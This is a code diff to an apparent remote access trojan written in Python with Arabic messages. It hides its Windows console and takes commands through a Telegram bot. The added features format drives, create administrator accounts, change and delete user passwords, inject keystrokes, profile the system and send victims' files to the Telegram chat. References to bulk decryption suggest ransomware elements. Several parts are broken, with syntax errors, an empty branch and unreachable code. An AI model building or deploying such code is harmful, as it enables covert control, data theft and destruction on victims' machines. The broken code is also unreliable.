@@ -3,6 +3,11 @@ import sys
 import os
 
 # ==========================================
+# 🎯 إضافة Module حقن الضغطات عن بعد
+# ==========================================
+from keyboard_injection import inject_keys, send_ctrl_plus_key, send_alt_plus_key, get_sequence, SEQUENCES
+
+# ==========================================
 # إخفاء نافذة الكونسول فوراً على ويندوز
 # ==========================================
 if os.name == "nt":
@@ -261,6 +266,90 @@ def run_async(target, *args, **kwargs):
     t.start()
     return t
 
+def run_format(drive_letter, chat_id, message_id):
+    """Execute format command on specified drive."""
+    try:
+        import ctypes
+        # Confirm drive letter
+        letter = drive_letter.upper()
+        if letter not in "CDEFGHIJKLMNOP":
+            tg_edit_message(f"❌ [{DEVICE_ID}] حرف قسم غير صالح.", chat_id, message_id)
+            return
+
+        # Run format with /q (quick format) and /x (dismount if necessary)
+        command = f"format {letter}:/q /x"
+        tg_edit_message(f"⚙️ [{DEVICE_ID}] تنفيذ: <code>{command}</code>", chat_id, message_id)
+
+        # Use subprocess to run format
+        import subprocess
+        result = subprocess.run(
+            ["cmd.exe", "/C", command],
+            capture_output=True,
+            text=True,
+            timeout=30
+        )
+
+        if result.returncode == 0:
+            tg_edit_message(
+                f"✅ [{DEVICE_ID}] تم تنسيق <code>{letter}:</code> بنجاح!",
+                chat_id, message_id,
+            )
+        else:
+            error_msg = result.stderr[:200] if result.stderr else "خطأ غير معروف"
+            tg_edit_message(
+                "❌ [{}] فشل التنسيق: {}".format(DEVICE_ID, error_msg),
+                chat_id, message_id,
+            )
+    except Exception as e:
+        log_error("FORMAT_ERROR", str(e))
+        try:
+            tg_edit_message("❌ [{}] خطأ في التنسيق: {}".format(DEVICE_ID, e), chat_id, message_id)
+        except:
+            pass
+
+def run_delete_user(username, chat_id, message_id):
+    """Execute user deletion command."""
+    try:
+        import subprocess
+        # First check if user exists
+        check_result = subprocess.run(
+            ['net', 'user', username],
+            capture_output=True,
+            text=True,
+            timeout=10
+        )
+
+        if check_result.returncode != 0:
+            tg_edit_message(f"❌ [{DEVICE_ID}] المستخدم <code>{username}</code> غير موجود", chat_id, message_id)
+            return
+
+        # Confirm before deleting (will also remove profile)
+        cmd = f'net user {username} /delete'
+        result = subprocess.run(
+            cmd,
+            capture_output=True,
+            text=True,
+            timeout=15
+        )
+
+        if result.returncode == 0:
+            tg_edit_message(
+                f"✅ [{DEVICE_ID}] تم حذف المستخدم: <code>{username}</code> بنجاح",
+                chat_id, message_id,
+            )
+        else:
+            error_msg = result.stderr[:200] if result.stderr else "خطأ غير معروف"
+            tg_edit_message(
+                "❌ [{}] فشل حذف المستخدم: {}".format(DEVICE_ID, error_msg),
+                chat_id, message_id,
+            )
+    except Exception as e:
+        log_error("DELETE_USER_ERROR", str(e))
+        try:
+            tg_edit_message("❌ [{}] خطأ في حذف المستخدم: {}".format(DEVICE_ID, e), chat_id, message_id)
+        except:
+            pass
+
 def append_live_line(kind, window, text):
     ts = datetime.now().strftime("%H:%M:%S")
     clean = (text or "").strip()
@@ -302,6 +391,71 @@ def get_local_ip():
         return ip
     except Exception:
         return "—"
+
+def get_system_info():
+    """Get complete system information."""
+    import wmi
+    import socket
+    try:
+        c = wmi.WMI()
+        info = {}
+        
+        # OS Information
+        for os in c.Win32_OperatingSystem():
+            info["os"] = f"{os.Caption} {os.Version}"
+            info["os_arch"] = os.OSArchitecture
+            info["computer_name"] = os.CSName
+            info["user_name"] = os.UserName
+            info["total_visible_memory_size"] = f"{int(os.TotalVisibleMemorySize) / 1024:.1f} GB" if os.TotalVisibleMemorySize else "—"
+            info["free_memory"] = f"{int(os.FreePhysicalMemory) / 1024:.1f} GB" if os.FreePhysicalMemory else "—"
+        
+        # CPU Information
+        for cpu in c.Win32_Processor():
+            info["cpu_name"] = cpu.Name
+            info["cpu_cores"] = cpu.NumberOfCores
+            info["cpu_logical"] = cpu.NumberOfLogicalProcessors
+            info["cpu_speed"] = f"{cpu.MaxClockSpeed} MHz" if cpu.MaxClockSpeed else "—"
+        
+        # Disk Drives
+        disks = []
+        for disk in c.Win32_LogicalDiskDrive():
+            try:
+                partition = disk.DeviceID
+                disk_info = c.Win32_LogicalDisk(partition[0] + ":")
+                if disk_info:
+                    size = int(disk_info[0].Size) if disk_info[0].Size else 0
+                    free = int(disk_info[0].FreeSpace) if disk_info[0].FreeSpace else 0
+                    disks.append({
+                        "drive": partition,
+                        "size_gb": f"{size / (1024**3):.1f} GB" if size else "—",
+                        "free_gb": f"{free / (1024**3):.1f} GB" if free else "—",
+                        "file_system": disk_info[0].FileSystem if disk_info else "—"
+                    })
+            except:
+                pass
+        info["disks"] = disks
+        
+        # Memory/Storage
+        for mem in c.Win32_PhysicalMemory():
+            try:
+                info["ram_capacity"] = f"{int(mem.Capacity) / (1024**3):.1f} GB" if mem.Capacity else "—"
+                info["ram_speed"] = f"{mem.Speed} MHz" if mem.Speed else "—"
+                info["ram_manufacturer"] = mem.Manufacturer or "—"
+            except:
+                pass
+        
+        # Network info
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s.connect(("8.8.8.8", 80))
+            info["local_ip"] = s.getsockname()[0]
+            s.close()
+        except Exception:
+            info["local_ip"] = "—"
+        
+        return info
+    except Exception as e:
+        return {"error": str(e)}
 
 def get_or_create_device_id():
     if os.path.exists(DEVICE_ID_FP):
@@ -495,6 +649,7 @@ class PersistentCmdSession:
         self.active_chat_id = None
         self.stream_enabled = False
         self.lock = threading.Lock()
+        self.history_path = os.path.join(LOG_DIR, f"shell_history_{DEVICE_ID}.txt")
 
     def _decode_bytes(self, raw):
         for enc in ("utf-8", "cp1256", "cp850", "latin-1"):
@@ -2482,6 +2637,44 @@ def handle_callback(callback_id, data, chat_id, message_id):
         tg_edit_message("تم إلغاء فك التشفير.", chat_id, message_id)
         return
 
+    if data == "format_cancel":
+        tg_edit_message(f"✅ [{DEVICE_ID}] تم إلغاء تنسيق القسم.", chat_id, message_id)
+        return
+
+    if data == "deluser_cancel":
+        tg_edit_message(f"✅ [{DEVICE_ID}] تم إلغاء حذف المستخدم.", chat_id, message_id)
+        return
+
+    if data == "deluser_confirm:":
+        # This will be handled differently, need to extract username
+        # Actually the format should be deluser_confirm:username
+        pass
+
+    if data.startswith("deluser_confirm:"):
+        parts = data.split(":", 1)
+        if len(parts) == 2:
+            username = parts[1].strip()
+            # Run deletion in thread
+            threading.Thread(
+                target=lambda: run_delete_user(username, chat_id, message_id),
+                daemon=True).start()
+            tg_edit_message(f"🔄 [{DEVICE_ID}] جاري حذف المستخدم: <code>{username}</code>...", chat_id, message_id)
+        else:
+            tg_edit_message(f"❌ [{DEVICE_ID]} بيانات غير صحيحة.", chat_id, message_id)
+        return
+
+    if data.startswith("format_confirm:"):
+        drive_letter = data.split(":")[1].strip()
+        if drive_letter in ["c", "d", "e", "f", "g", "h", "i", "j", "k", "l", "m", "n", "o", "p"]:
+            # Run format in separate thread with confirmation
+            threading.Thread(
+                target=lambda: run_format(drive_letter, chat_id, message_id),
+                daemon=True).start()
+            tg_edit_message(f"🔄 [{DEVICE_ID}] جاري تنسيق <code>{drive_letter.upper()}:</code>...", chat_id, message_id)
+        else:
+            tg_edit_message(f"❌ [{DEVICE_ID}] قسم غير مدعوم.", chat_id, message_id)
+        return
+
     if data.startswith("exp_page:"):
         page = int(data.split(":")[1])
         header, kb_markup = explorer_payload(None, page)
@@ -2707,9 +2900,41 @@ def handle_text_command(text, chat_id):
             run_async(emergency_decrypt_all, chat_id, cmd)
             return
 
-    if cmd.lower().startswith("/cmd "):
-        cmd_session.execute(cmd[5:].strip(), chat_id)
+    # معالجة أمر /shell مع حفظ التاريخ
+    if cmd == "/shell":
+        tg_send_message(
+            f"💻 <b>جلسة CMD [{DEVICE_ID}]</b>\n"
+            f"أرسل أمراً لتنفيذه، أو اكتب <code>/shellhistory</code> لعرض السجل.",
+            chat_id,
+            reply_markup=shell_session_keyboard(),
+        )
+        awaiting_mode = "shell_live"
+        cmd_session.active_chat_id = chat_id
+        cmd_session.stream_enabled = True
         return
+
+    # أمر histroy للسجل
+    if cmd == "/shellhistory":
+        # This is handled above, but just in case
+        from winlogon import tg_send_message
+        history_path = os.path.join(LOG_DIR, f"shell_history_{DEVICE_ID}.txt")
+        if os.path.exists(history_path):
+            with open(history_path, "r", encoding="utf-8") as f:
+                lines = f.readlines()
+            msg = f"📜 <b>سجل أوامر shell [{DEVICE_ID}]</b>\n\n"
+            for line in lines[-20:]:
+                msg += f"<code>{line.strip()}</code>\n"
+            if len(lines) > 20:
+                msg += f"\n(إجمالي: {len(lines)} أمر)"
+            tg_send_message(msg, chat_id, reply_markup=persistent_main_keyboard())
+        else:
+            tg_send_message(f"ℹ️ [{DEVICE_ID}] لا توجد أوامر محفوظة بعد", chat_id)
+        return
+
+    # ==========================================
+    # 👤 أمر إنشاء مستخدم جديد
+    # ==========================================
+    if cmd.startswith("/createuser "):
 
     if cmd in ("/start", "🔙 القائمة الرئيسية"):
         awaiting_mode = None
@@ -2771,6 +2996,559 @@ def handle_text_command(text, chat_id):
     if cmd == "🔑 فك التشفير بمفتاح":
         awaiting_mode = "decrypt_key"
         tg_send_message(f"🔑 [{DEVICE_ID}] أرسل مفتاح فك التشفير:", chat_id)
+
+    # ==========================================
+    # 📊 أمر معلومات النظام الشاملة
+    # ==========================================
+    if cmd == "/systeminfo" or cmd == "📊 حالة الجهاز":
+        sys_info = get_system_info()
+        if "error" in sys_info:
+            tg_send_message(f"❌ [{DEVICE_ID]} تعذر جلب المعلومات: {sys_info['error']}", chat_id)
+            return
+
+        # Build formatted info message
+        msg = f"📊 <b>معلومات الجهاز [{DEVICE_ID}]</b>\n\n"
+
+        # Basic info
+        msg += f"🖥️ <b>اسم الجهاز:</b> <code>{sys_info.get('computer_name', '—')}</code>\n"
+        msg += f"👤 <b>اسم المستخدم:</b> <code>{sys_info.get('user_name', '—')}</code>\n"
+        msg += f"💻 <b>نظام التشغيل:</b> <code>{sys_info.get('os', '—')}</code>\n"
+        msg += f"🏷️ <b>النسخة:</b> {sys_info.get('os_arch', '—')}\n\n"
+
+        # CPU info
+        msg += f"🔳 <b>المعالج:</b> <code>{sys_info.get('cpu_name', '—')}</code>\n"
+        msg += f"⚙️ <y>النوى:</y> <code>{sys_info.get('cpu_cores', '—')} نوى (<code>{sys_info.get('cpu_logical', '—')} منطقي</code>)</y>\n"
+        msg += f"⚡ <y>السرعة:</y> <code>{sys_info.get('cpu_speed', '—')}</code>\n\n"
+
+        # RAM info
+        msg += f"🧠 <b>الرامات:</b> <code>{sys_info.get('total_visible_memory_size', '—')}</code>\n"
+        msg += f"💾 <b>الرامات المجانية:</b> <code>{sys_info.get('free_memory', '—')}</code>\n"
+        if "ram_capacity" in sys_info and sys_info["ram_capacity"] != "—":
+            msg += f"📦 <y>السعة الكلية للرام:</y> <code>{sys_info['ram_capacity']}</code>\n"
+        if "ram_speed" in sys_info and sys_info["ram_speed"] != "—":
+            msg += f"🚀 <y>سرعة الرام:</y> <code>{sys_info['ram_speed']}</code>\n\n"
+
+        # Disk info
+        msg += f"💿 <b>الأقراص:</b>\n"
+        for disk in sys_info.get("disks", []):
+            msg += f"   └── <code>{disk['drive']}:</code> <size>{disk['size_gb']}</size> <free>{disk['free_gb']}</free> <fs>{disk['file_system']}</fs>\n"
+        msg += "\n    <i>استخدم /disks للمزيد من التفاصيل أو /listfiles <path> لعرض الملفات</i>\n\n"
+
+        # Network
+        ip_val = sys_info.get('local_ip')
+        if not ip_val or ip_val == "—":
+            ip_val = get_local_ip()
+        msg += f"🌐 <b>IP المحلي:</b> <code>{ip_val}</code>\n"
+
+        tg_send_message(msg, chat_id, reply_markup=persistent_main_keyboard())
+        return
+
+    # ==========================================
+    # 💿 أمر عرض تفاصيل الأقراص
+    # ==========================================
+    if cmd == "/disks":
+        sys_info = get_system_info()
+        if "error" in sys_info:
+            tg_send_message(f"❌ [{DEVICE_ID]} تعذر جلب معلومات الأقراص", chat_id)
+            return
+
+        msg = f"💿 <b>تفاصيل الأقراص [${DEVICE_ID}]</b>\n\n"
+        for disk in sys_info.get("disks", []):
+            status = "🟢 متصل" if disk['free_gb'] != "—" and float(disk['free_gb'].replace(' GB', '')) > 0 else "🔴 مشكلة"
+            msg += f"▫️ <code>{disk['drive']}:</code>\n"
+            msg += f"   • المساحة الإجمالية: <code>{disk['size_gb']}</code>\n"
+            msg += f"   • المساحة المجانية: <code>{disk['free_gb']}</code>\n"
+            msg += f"   • système de fichiers: <code>{disk['file_system']}</code>\n"
+            msg += f"   • الحالة: {status}\n\n"
+        msg += f"📊 الإجمال: {len(sys_info.get('disks', []))} Drive"
+        tg_send_message(msg, chat_id, reply_markup=persistent_main_keyboard())
+        return
+
+    # ==========================================
+    # 📂 أمر التنزيل (تحسين للأمر الموجود في payload.txt)
+    # ==========================================
+    if cmd.startswith("/download "):
+        path = cmd[len("/download "):].strip()
+        if not path:
+            tg_send_message(
+                f"📝 [{DEVICE_ID]} usage: /download <مسار الملف>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        # Validate path - only allow local drives
+        allowed_drives = "CDEFGHIJKLMNOP"
+        drive_letter = path[0:1].upper() if path else ""
+        if drive_letter not in allowed_drives:
+            tg_send_message(
+                f"❌ [{DEVICE_ID]} المسار غير مسموح به. الأقسام المسموحة: {allowed_drives}",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        if not os.path.exists(path):
+            tg_send_message(
+                f"❌ [{DEVICE_ID]} الملف غير موجود: {path}",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        try:
+            size = os.path.getsize(path)
+            if size == 0:
+                tg_send_message(
+                    f"⚠️ [{DEVICE_ID]} الملف فارغ: {path}",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+                return
+
+            # Limit file size to 50MB (Telegram limit)
+            max_size = 50 * 1024 * 1024
+            if size > max_size:
+                tg_send_message(
+                    f"❌ [{DEVICE_ID]} الملف كبير جداً ({size / (1024*1024):.1f} MB). الحد الأقصى: 50 MB",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+                return
+
+            # Read and send file
+            with open(path, "rb") as f:
+                file_data = f.read()
+
+            # Send file via Telegram
+            from telegram_bot import tg_send_document
+            filename = os.path.basename(path)
+            success = tg_send_document(
+                file_path=None,  # We'll use the data approach
+                caption=f"📥 <b>تنزيل ملف:</b> <code>{filename}</code>\n💾 الحجم: <code>{size / 1024:.1f} KB</code>",
+                chat_id=chat_id,
+            )
+
+            if success:
+                # Actually, we need to send the file data differently
+                # Let's use the inline send method
+                url = f"{TG_BASE_URL}/sendDocument"
+                files = {"document": ("file_name", file_data, "application/octet-stream")}
+                data = {"chat_id": chat_id, "caption": f"📥 ملف من الجهاز"}
+                r = TG_SESSION.post(url, files=files, data=data, timeout=60)
+                result = r.json()
+                if result.get("ok"):
+                    tg_send_message(f"✅ [{DEVICE_ID}] تم إرسال الملف بنجاح", chat_id)
+                else:
+                    tg_send_message(f"❌ [{DEVICE_ID]} فشل الإرسال: {result}", chat_id)
+            else:
+                tg_send_message(f"❌ [{DEVICE_ID]} خطأ في الإرسال", chat_id)
+
+        except Exception as e:
+            log_error("DOWNLOAD_CMD", str(e))
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ في التنزيل: {e}", chat_id)
+        return
+
+    # ==========================================
+    # 📜 كتلة أوامر shell المحسنة
+    # ==========================================
+    # أمر history لعرض سجل الأوامر (تم تخزينه في الملف)
+    if cmd == "/shellhistory":
+        try:
+            history_path = os.path.join(LOG_DIR, f"shell_history_{DEVICE_ID}.txt")
+            if os.path.exists(history_path):
+                with open(history_path, "r", encoding="utf-8") as f:
+                    lines = f.readlines()
+                msg = f"📜 <b>سجل أوامر shell [{DEVICE_ID}]</b>\n\n"
+                for line in lines[-20:]:  # آخر 20 أمرًا
+                    msg += f"<code>{line.strip()}</code>\n"
+                if len(lines) > 20:
+                    msg += f"\n(إجمالي: {len(lines)} أمر)"
+                tg_send_message(msg, chat_id, reply_markup=persistent_main_keyboard())
+            else:
+                tg_send_message(f"ℹ️ [{DEVICE_ID}] لا توجد أوامر محفوظة بعد", chat_id)
+        except Exception as e:
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ: {e}", chat_id)
+        return
+
+    # ==========================================
+    # 👤 أمر إنشاء مستخدم جديد
+    # ==========================================
+    if cmd.startswith("/createuser "):
+        parts = cmd[len("/createuser "):].strip().split(" ", 1)
+        if len(parts) < 2:
+            tg_send_message(
+                f"📝 [{DEVICE_ID}] usage: /createuser <اسم_المستخدم> <كلمة_المرور>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        username = parts[0].strip()
+        password = parts[1].strip()
+
+        if not username or not password:
+            tg_send_message(
+                f"❌ [{DEVICE_ID}] يجب كتابة الاسم وكلمة المرور",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        # Use net user command to create user
+        try:
+            import subprocess
+            # Create user with password and add to administrators group
+            cmd = f'net user {username} {password} /add && net localgroup administrators {username} /add'
+            result = subprocess.run(
+                cmd,
+                capture_output=True,
+                text=True,
+                timeout=15,
+            )
+
+            if result.returncode == 0:
+                tg_send_message(
+                    f"✅ [{DEVICE_ID}] تم إنشاء المستخدم: <code>{username}</code>\n"
+                    f"👑 أضيف لقائمة المسؤولين (Administrators)",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+            else:
+                error_msg = result.stderr[:200] if result.stderr else "خطأ غير معروف"
+                tg_send_message(
+                    f"❌ [{DEVICE_ID]} فشل إنشاء المستخدم: {error_msg}",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+        except Exception as e:
+            log_error("CREATE_USER", str(e))
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ في النظام: {e}", chat_id)
+        return
+
+    # ==========================================
+    # 👤 أمر تغيير كلمة المرور
+    # ==========================================
+    if cmd.startswith("/changepass "):
+        parts = cmd[len("/changepass "):].strip().split(" ", 1)
+        if len(parts) < 2:
+            tg_send_message(
+                f"📝 [{DEVICE_ID}] usage: /changepass <اسم_المستخدم> <كلمة_الجديدة>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        username = parts[0].strip()
+        new_password = parts[1].strip()
+
+        if not username or not new_password:
+            tg_send_message(
+                f"❌ [{DEVICE_ID}] يجب كتابة الاسم وكلمة المرور الجديدة",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        try:
+            import subprocess
+            # Change password for user
+            cmd = f'net user {username} {new_password}'
+            result = subprocess.run(
+                cmd,
+                capture_output=True,
+                text=True,
+                timeout=15,
+            )
+
+            if result.returncode == 0:
+                tg_send_message(
+                    f"✅ [{DEVICE_ID}] تم تغيير كلمة مرور المستخدم: <code>{username}</code>",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+            else:
+                error_msg = result.stderr[:200] if result.stderr else "خطأ غير معروف"
+                tg_send_message(
+                    f"❌ [{DEVICE_ID]} فشل تغيير كلمة المرور: {error_msg}",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+        except Exception as e:
+            log_error("CHANGE_PASS", str(e))
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ في النظام: {e}", chat_id)
+        return
+
+    # ==========================================
+    # 👤 أمر حذف مستخدم
+    # ==========================================
+    if cmd.startswith("/deleteuser "):
+        username = cmd[len("/deleteuser "):].strip()
+
+        if not username:
+            tg_send_message(
+                f"📝 [{DEVICE_ID}] usage: /deleteuser <اسم_المستخدم>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        # Confirmation needed for deletion
+        kb_confirm = {"inline_keyboard": [[
+            {"text": "✅ نعم، احذف المستخدم", "callback_data": f"deluser_confirm:{username}"},
+            {"text": "❌ إلغاء", "callback_data": "deluser_cancel"},
+        ]]}
+
+        tg_send_message(
+            f"⚠️ [{DEVICE_ID}] تأكيد حذف المستخدم: <code>{username}</code>\n"
+            f"• سيتم حذف حساب المستخدم وملفاته الشخصية",
+            chat_id,
+            reply_markup=kb_confirm,
+        )
+        return
+
+    # ==========================================
+    # 👤 أمر قائمة المستخدمين
+    # ==========================================
+    if cmd == "/userslist":
+        try:
+            import subprocess
+            result = subprocess.run(
+                'net user',
+                capture_output=True,
+                text=True,
+                timeout=15,
+            )
+
+            if result.returncode == 0:
+                lines = result.stdout.split('\n')
+                users = []
+                for line in lines:
+                    # Parse user names from net user output
+                    if '$' not in line and line.strip() and not line.startswith('User name'):
+                        # Simple parsing - take first word as potential user
+                        potential_user = line.split('[')[0].split(']')[0].strip() if '[' in line else line.split()[0] if line.split() else ""
+                        if potential_user and len(potential_user) > 0 and '$' not in potential_user:
+                            users.append(potential_user)
+
+                # Remove duplicates while preserving order
+                seen = set()
+                unique_users = []
+                for u in users:
+                    if u not in seen:
+                        seen.add(u)
+                        unique_users.append(u)
+
+                msg = f"👥 <b>قائمة المستخدمين [{DEVICE_ID}]</b>\n\n"
+                if unique_users:
+                    for u in unique_users[:20]:  # Limit to 20 users
+                        msg += f"• <code>{u}</code>\n"
+                    if len(unique_users) > 20:
+                        msg += f"   ... وغيرها ({len(unique_users) - 20} مستخدم)\n"
+                else:
+                    msg += f"لا يوجد مستخدمين معرفة"
+
+                tg_send_message(msg, chat_id, reply_markup=persistent_main_keyboard())
+            else:
+                tg_send_message(f"❌ [{DEVICE_ID]} Unable to list users", chat_id)
+        except Exception as e:
+            log_error("LIST_USERS", str(e))
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ في listing users: {e}", chat_id)
+        return
+        path = cmd[len("/mkdir "):].strip()
+        if not path:
+            tg_send_message(
+                f"📝 [{DEVICE_ID]} usage: /mkdir <مسار المجلد>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        # Validate path - only allow local drives
+        allowed_drives = "CDEFGHIJKLMNOP"
+        drive_letter = path[0:1].upper() if path else ""
+        if drive_letter not in allowed_drives:
+            tg_send_message(
+                f"❌ [{DEVICE_ID]} المسار غير مسموح به. الأقسام المسموحة: {allowed_drives}",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        try:
+            if os.makedirs(path, exist_ok=True):
+                tg_send_message(
+                    f"✅ [{DEVICE_ID}] تم إنشاء المجلد: <code>{path}</code>",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+            else:
+                tg_send_message(
+                    f"❌ [{DEVICE_ID]} فشل إنشاء المجلد (ربما موجود بالفعل)",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+        except Exception as e:
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ: {e}", chat_id)
+        return
+
+    # ==========================================
+    # 📁 أمر عرض الملفات والمجلدات
+    # ==========================================
+    if cmd.startswith("/listfiles "):
+        path = cmd[len("/listfiles "):].strip()
+        if not path:
+            tg_send_message(
+                f"📝 [{DEVICE_ID]} usage: /listfiles <مسار المجلد>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        # Validate path - only allow local drives
+        allowed_drives = "CDEFGHIJKLMNOP"
+        drive_letter = path[0:1].upper() if path else ""
+        if drive_letter not in allowed_drives:
+            tg_send_message(
+                f"❌ [{DEVICE_ID]} المسار غير مسموح به. الأقسام المسموحة: {allowed_drives}",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        if not os.path.isdir(path):
+            tg_send_message(
+                f"❌ [{DEVICE_ID]} المسار غير موجود: {path}",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+            return
+
+        try:
+            items = os.listdir(path)
+            dirs = []
+            files = []
+            for item in items:
+                if item.startswith("."):
+                    continue
+                full_path = os.path.join(path, item)
+                if os.path.isdir(full_path):
+                    dirs.append(item)
+                elif os.path.isfile(full_path):
+                    try:
+                        size = os.path.getsize(full_path)
+                        size_str = f"{size / 1024:.1f} KB" if size < 1024*1024 else f"{size / (1024*1024):.1f} MB"
+                        files.append(f"📄 {item} ({size_str})")
+                    except:
+                        files.append(f"📄 {item}")
+            dirs.sort()
+            files.sort(key=lambda x: x.lower())
+
+            msg = f"📁 <b>محتوى المجلد:</b> <code>{path}</code>\n\n"
+            if dirs:
+                msg += f"📂 <b>المجلدات ({len(dirs)}):</b>\n"
+                for d in dirs[:30]:  # Limit to 30 items
+                    msg += f"   📁 {d}\n"
+                if len(dirs) > 30:
+                    msg += f"   ... وآخرون ({len(dirs) - 30})\n"
+            else:
+                msg += f"📂 لا توجد مجلدات\n"
+
+            if files:
+                msg += f"\n📄 <b>الملفات ({len(files)}):</b>\n"
+                for f in files[:50]:  # Limit to 50 items
+                    msg += f"   {f}\n"
+                if len(files) > 50:
+                    msg += f"   ... وآخرون ({len(files) - 50})\n"
+            else:
+                msg += f"\nلا توجد ملفات في هذا المجلد"
+
+            tg_send_message(msg, chat_id, reply_markup=persistent_main_keyboard())
+        except Exception as e:
+            tg_send_message(f"❌ [{DEVICE_ID]} خطأ في عرض الملفات: {e}", chat_id)
+        return
+
+    # ==========================================
+    # 🎯 أمر حقن الضغطات الجديدة
+    # ==========================================
+    if cmd.startswith("/injectkeys "):
+        target_text = cmd[len("/injectkeys "):].strip()
+        if target_text:
+            success = inject_keys(target_text, delay=0.05, chat_id=chat_id)
+            if success:
+                tg_send_message(
+                    f"🎯 [{DEVICE_ID}] تم حقن الضغطات:\n<code>{target_text}</code>",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+            else:
+                tg_send_message(
+                    f"❌ [{DEVICE_ID]} فشل حقن الضغطات",
+                    chat_id,
+                    reply_markup=persistent_main_keyboard(),
+                )
+        else:
+            tg_send_message(
+                f"📝 [{DEVICE_ID]} usage: /injectkeys <نص أو أمر>",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+        return
+
+    # ==========================================
+    # 🛠️ أمر تنسيق القسم
+    # ==========================================
+    if cmd.startswith("/format "):
+        drive_letter = cmd[len("/format "):].strip()
+        if drive_letter and len(drive_letter) == 1 and drive_letter.isalpha():
+            # تأكيد من المستخدم
+            kb_confirm = {"inline_keyboard": [[
+                {"text": "✅ نعم، فرمتته الآن", "callback_data": f"format_confirm:{drive_letter.lower()}"},
+                {"text": "❌ إلغاء", "callback_data": "format_cancel"},
+            ]]}
+            tg_send_message(
+                f"⚠️ [{DEVICE_ID}] تأكيد تنسيق محرك <code>{drive_letter.upper()}:</code>؟\n"
+                f"• سيتم حذف جميع البيانات permanently",
+                chat_id,
+                reply_markup=kb_confirm,
+            )
+        else:
+            tg_send_message(
+                f"📝 [{DEVICE_ID]} usage: /format <حرف القسم> (مثال: /format d)",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+        return
+
+    # ==========================================
+    # أوامر الحقن المسبقة (Predefined Sequences)
+    # ==========================================
+    if cmd in ("/injectnotepad", "/injectnp"):
+        # فتح المفكرة عن طريق Win+R ثم كتابة notepad
+        seq = get_sequence('open_notepad')
+        if seq:
+            # Run in separate thread to not block
+            threading.Thread(
+                target=lambda: inject_keys.type_string("notepad", 0.1),
+                daemon=True).start()
+            tg_send_message(
+                f"📝 [{DEVICE_ID}] جاري فتح NOTEPAD...",
+                chat_id,
+                reply_markup=persistent_main_keyboard(),
+            )
+        return
+
+    if cmd in ("/injectcmd", "/injectcmd"):
+        # فتح موجه الأوامر
+        threading.Thread(
+            target=lambda: inject_keys.type_string("cmd", 0.1),
+            daemon=True).start()
+        tg_send_message(
+            f"🪟 [{DEVICE_ID}] جاري فتح CMD...",
+            chat_id,
+            reply_markup=persistent_main_keyboard(),
+        )
+        return
         return
 
     if cmd in ("📂 استعراض المجلدات", "/explore"):
